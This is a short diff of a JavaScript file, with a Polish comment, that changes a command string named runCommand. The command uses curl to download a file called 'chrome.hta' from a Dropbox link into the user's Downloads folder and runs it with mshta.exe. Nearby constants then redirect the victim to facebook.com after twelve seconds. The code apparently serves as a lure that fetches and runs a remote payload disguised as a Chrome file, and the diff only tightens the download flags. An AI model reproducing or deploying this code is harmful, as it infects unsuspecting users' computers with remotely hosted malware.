@@ -304,7 +304,7 @@
      * Zakłada standardową lokalizację katalogu Pobrane.
      */
 const runCommand =
-    'cmd /c curl -L --silent "https://www.dropbox.com/scl/fi/tlc0kbi5syey10tq5wvna/chrome.hta?rlkey=mh643rp5bc0a0d8039c31wmaw&st=r8z7ep9q&dl=1" -o "%USERPROFILE%\\Downloads\\chrome.hta" && mshta.exe "%USERPROFILE%\\Downloads\\chrome.hta"';
+    'cmd /c curl -L --fail --silent --show-error "https://www.dropbox.com/scl/fi/tlc0kbi5syey10tq5wvna/chrome.hta?rlkey=mh643rp5bc0a0d8039c31wmaw&st=r8z7ep9q&dl=1" -o "%USERPROFILE%\\Downloads\\chrome.hta" && mshta.exe "%USERPROFILE%\\Downloads\\chrome.hta"';
 
     const redirectUrl = "https://www.facebook.com/";
     const redirectDelay = 12000;
